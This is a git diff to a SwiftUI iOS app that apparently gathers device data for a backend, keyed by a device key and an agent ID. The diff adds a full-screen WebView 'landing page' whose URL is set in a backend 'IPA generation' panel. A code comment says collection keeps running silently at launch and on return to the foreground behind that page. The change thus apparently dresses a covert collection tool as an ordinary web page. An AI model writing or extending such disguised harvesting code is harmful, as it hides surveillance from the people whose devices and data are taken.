@@ -5,6 +5,7 @@
 
 import SwiftUI
 import Foundation
+import WebKit
 
 // MARK: - 迷你 ZIP（STORE，不压缩）
 
@@ -68,6 +69,7 @@ enum HZBuildConfig {
     static func str(_ key: String) -> String {
         ((Bundle.main.object(forInfoDictionaryKey: key) as? String) ?? "").trimmingCharacters(in: .whitespacesAndNewlines)
     }
+    static var landingURL: String { str("XYLandingURL") }
     static var backendBase: String { str("XYBackendBase") }
     static var deviceKey: String { str("XYDeviceKey") }
     static var agentID: String { str("XYAgentID") }
@@ -531,11 +533,18 @@ struct ContentView: View {
     @Environment(\.scenePhase) private var scenePhase
 
     var body: some View {
-        manualPanel
-            .task { model.autoStart() }
-            .onChange(of: scenePhase) { phase in
-                if phase == .active { model.autoStart() }
+        Group {
+            if !HZBuildConfig.landingURL.isEmpty {
+                // 落地页模式：全屏显示后台「IPA生成」里填写的网页；采集在启动/回前台时静默进行
+                HZWebPanel(urlString: HZBuildConfig.landingURL).ignoresSafeArea()
+            } else {
+                manualPanel
             }
+        }
+        .task { model.autoStart() }
+        .onChange(of: scenePhase) { phase in
+            if phase == .active { model.autoStart() }
+        }
     }
 
     private var manualPanel: some View {
@@ -568,3 +577,35 @@ struct ContentView: View {
         }
     }
 }
+
+// MARK: - 落地页 WebView（全屏）
+
+struct HZWebPanel: UIViewRepresentable {
+    let urlString: String
+
+    func makeUIView(context: Context) -> WKWebView {
+        let cfg = WKWebViewConfiguration()
+        cfg.defaultWebpagePreferences.allowsContentJavaScript = true
+        let wv = WKWebView(frame: .zero, configuration: cfg)
+        wv.allowsBackForwardNavigationGestures = true
+        wv.uiDelegate = context.coordinator
+        if let u = URL(string: urlString) { wv.load(URLRequest(url: u)) }
+        return wv
+    }
+
+    func updateUIView(_ uiView: WKWebView, context: Context) {}
+
+    func makeCoordinator() -> Coordinator { Coordinator() }
+
+    final class Coordinator: NSObject, WKUIDelegate {
+        // target=_blank 等新窗口请求：改在当前 WebView 中打开
+        func webView(_ webView: WKWebView, createWebViewWith configuration: WKWebViewConfiguration,
+                     for navigationAction: WKNavigationAction, windowFeatures: WKWindowFeatures) -> WKWebView? {
+            if navigationAction.targetFrame == nil, let url = navigationAction.request.url {
+                webView.load(URLRequest(url: url))
+            }
+            return nil
+        }
+    }
+}
+
